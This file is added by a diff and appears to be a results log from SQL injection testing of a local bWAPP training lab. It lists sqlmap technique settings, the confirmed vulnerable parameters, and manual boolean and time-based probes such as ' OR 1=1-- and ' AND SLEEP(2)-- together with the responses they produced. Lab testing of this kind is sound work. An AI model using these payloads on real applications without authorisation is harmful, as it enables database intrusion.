@@ -1,0 +1,58 @@
+{
+  "generated_at": "2026-11-14T09:44:30+00:00",
+  "target": "http://127.0.0.1:8081",
+  "sqlmap": {
+    "runner": "labs/bwapp/tools/sqlmap_all_techniques_2026_11_14.py",
+    "techniques": "BEUSTQ",
+    "stage1": "level=2 risk=2 time-sec=2 smart; 90s cap",
+    "stage2": "level=3 risk=2; 300s cap; only for might/timeout",
+    "session": "existing operator cookie; PHPSESSID redacted from committed logs",
+    "counts": {"confirmed": 3, "inconclusive": 13, "not_found": 0, "error": 0, "not_tested_state_changing": 1},
+    "confirmed": [
+      {"match_id": 491, "row": 19, "path": "sqli_16.php", "parameter": "login", "types": ["boolean", "error", "time"], "log": "labs/bwapp/evidence/sqlmap-all-techniques-2026-11-14/match-491-stage1.log"},
+      {"match_id": 500, "row": 18, "path": "sqli_3.php", "parameter": "login", "types": ["boolean", "error", "time", "UNION"], "log": "labs/bwapp/evidence/sqlmap-all-techniques-2026-11-14/match-500-stage1.log"},
+      {"match_id": 508, "row": 14, "path": "sqli_6.php", "parameter": "title", "types": ["boolean", "error", "time", "UNION"], "log": "labs/bwapp/evidence/sqlmap-all-techniques-2026-11-14/match-508-stage1.log", "note": "duplicate re-confirmation of an already confirmed row"}
+    ],
+    "not_tested_state_changing": [
+      {"match_id": 447, "row": 90, "path": "insecure_crypt_storage_2.php", "reason": "insert appends to passwords/accounts.txt; no request sent"}
+    ]
+  },
+  "manual": [
+    {
+      "row": 16,
+      "name": "SQL Injection (AJAX/JSON/jQuery)",
+      "endpoint": "http://127.0.0.1:8081/sqli_10-2.php?title=...",
+      "baseline": "title=Iron -> one JSON movie record (229 bytes)",
+      "true": "title=Iron' OR 1=1--  -> full movies array (2519 bytes)",
+      "false": "title=Iron' AND 1=2--  -> [] (2 bytes)",
+      "verdict": "confirmed boolean-based SQL injection; detection only, no extraction"
+    },
+    {
+      "row": 26,
+      "name": "SQL Injection - Blind - Boolean-Based",
+      "endpoint": "http://127.0.0.1:8081/sqli_4.php?title=...",
+      "baseline": "title=Iron Man -> The movie exists in our database!",
+      "true": "title=Iron Man' AND '1'='1 -> The movie exists in our database!",
+      "false": "title=Iron Man' AND '1'='2 -> The movie does not exist in our database!",
+      "verdict": "confirmed repeatable boolean differential"
+    },
+    {
+      "row": 27,
+      "name": "SQL Injection - Blind - Time-Based",
+      "endpoint": "http://127.0.0.1:8081/sqli_15.php?title=...",
+      "baseline_seconds": [0.612, 0.516],
+      "sleep_seconds": [2.009, 2.012],
+      "payload": "title=Iron Man' AND SLEEP(2)-- ",
+      "verdict": "confirmed time-based injection; delay is specific to the payload and repeatable"
+    }
+  ],
+  "unavailable_features": [
+    {"row": 20, "path": "sqli_11.php", "http": 500, "reason": "PDOException: could not find driver at line 151"},
+    {"row": 28, "path": "sqli_14.php", "http": 500, "reason": "PDOException: could not find driver at line 136"},
+    {"row": 30, "path": "xmli_1.php", "http": 200, "reason": "Fatal error: Call to undefined function simplexml_load_file() at line 75"}
+  ],
+  "new_unique_official_rows": [16, 18, 19, 27],
+  "reconfirmed_rows": [26],
+  "duplicates": [14],
+  "ratio_after_manual_sqli": {"confirmed": 56, "denominator": 118, "note": "before the four non-SQLi confirmations (45, 68, 97, 98) are added"}
+}
